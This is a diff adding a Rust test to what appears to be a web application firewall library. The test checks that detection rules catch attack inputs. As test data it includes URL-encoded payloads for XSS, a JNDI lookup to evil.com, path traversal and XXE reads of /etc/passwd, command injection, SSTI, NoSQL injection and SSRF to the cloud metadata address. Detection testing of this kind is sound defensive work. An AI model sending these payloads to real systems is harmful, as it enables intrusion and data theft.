@@ -180,3 +180,62 @@ fn detect_sqli2_matches_by_tier_and_captures_the_construct() {
 
     assert!(ModSecurity::from_string(r#"SecRule ARGS "@detectSQLi2 loud" "id:9,pass""#).is_err());
 }
+
+#[test]
+fn semantic_phase_operators_detect_and_capture_constructs() {
+    let rules = r#"
+        SecRule ARGS:q "@detectXSS2" "id:101,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectLookup" "id:102,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectPath" "id:103,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectRCE" "id:104,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectSSTI" "id:105,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectNoSQL" "id:106,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectSSRF" "id:107,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectXXE" "id:108,phase:2,pass,log,capture,setvar:tx.c=%{tx.0}"
+        SecRule ARGS:q "@detectSemantic" "id:109,phase:2,pass,log"
+        SecRule ARGS:q "@detectSemantic high decode" "id:110,phase:2,pass,log"
+        SecRule ARGS:q "@detectSemantic langs=sql,xss high" "id:111,phase:2,pass,log"
+    "#;
+    let matched = |q: &str| run(rules, Some("application/x-www-form-urlencoded"), q);
+
+    assert!(has(&matched("q=%3Cscript%3Ealert(1)%3C/script%3E"), "101"));
+    assert!(has(
+        &matched("q=%24%7Bjndi%3Aldap%3A//evil.com/a%7D"),
+        "102"
+    ));
+    assert!(has(&matched("q=../../etc/passwd"), "103"));
+    assert!(has(&matched("q=127.0.0.1+%26%26+whoami"), "104"));
+    assert!(has(&matched("q=%7B%7B7*7%7D%7D"), "105"));
+    assert!(has(&matched("q=%7B%22%24ne%22%3A%22%22%7D"), "106"));
+    assert!(has(
+        &matched("q=http%3A//169.254.169.254/latest/meta-data/"),
+        "107"
+    ));
+    assert!(has(
+        &matched(
+            "q=%3C!DOCTYPE+x+%5B%3C!ENTITY+a+SYSTEM+%22file%3A///etc/passwd%22%3E%5D%3E%3Cx/%3E"
+        ),
+        "108"
+    ));
+
+    // Double-URL-encoded XSS: raw @detectSemantic misses it, `decode` catches it.
+    let double_xss = matched("q=%25253Cscript%25253Ealert(1)%25253C%25252Fscript%25253E");
+    assert!(!has(&double_xss, "109") && has(&double_xss, "110"));
+
+    // Language filter on @detectSemantic: SSRF does not trigger langs=sql,xss.
+    let ssrf = matched("q=http%3A//169.254.169.254/latest/meta-data/");
+    assert!(has(&ssrf, "109") && !has(&ssrf, "111"));
+
+    // Benign query triggers nothing.
+    assert!(matched("q=hello+world+2026").is_empty());
+
+    // Invalid options rejected at load time.
+    for bad in [
+        r#"SecRule ARGS "@detectXSS2 extreme" "id:1,pass""#,
+        r#"SecRule ARGS "@detectSemantic unknownopt" "id:2,pass""#,
+        r#"SecRule ARGS "@detectSemantic langs=" "id:3,pass""#,
+        r#"SecRule ARGS "@detectSemantic langs=bogus" "id:4,pass""#,
+    ] {
+        assert!(ModSecurity::from_string(bad).is_err(), "{bad}");
+    }
+}
